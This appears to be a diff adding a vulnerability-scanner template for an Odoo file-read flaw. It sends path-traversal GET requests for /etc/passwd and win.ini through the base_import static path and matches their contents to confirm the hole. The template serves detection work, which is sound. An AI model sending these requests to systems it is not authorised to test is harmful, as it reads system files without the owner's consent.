@@ -1,0 +1,36 @@
+id: odoo-file-read
+info:
+    name: odoo-file-read
+    author: xlens
+    severity: medium
+    reference:
+        - https://quake.360.cn/quake/#/vulDetail/QH-202006-1954/checked
+    tags: xlens-seed,odoo-file-read
+http:
+    - id: linux0
+      method: GET
+      path:
+        - '{{BaseURL}}/base_import/static/etc/passwd'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - 'root:[x*]:0:0:'
+    - id: win0
+      method: GET
+      path:
+        - '{{BaseURL}}/base_import/static/c:/windows/win.ini'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - for 16-bit app support
+flow: http(1) || http(0)
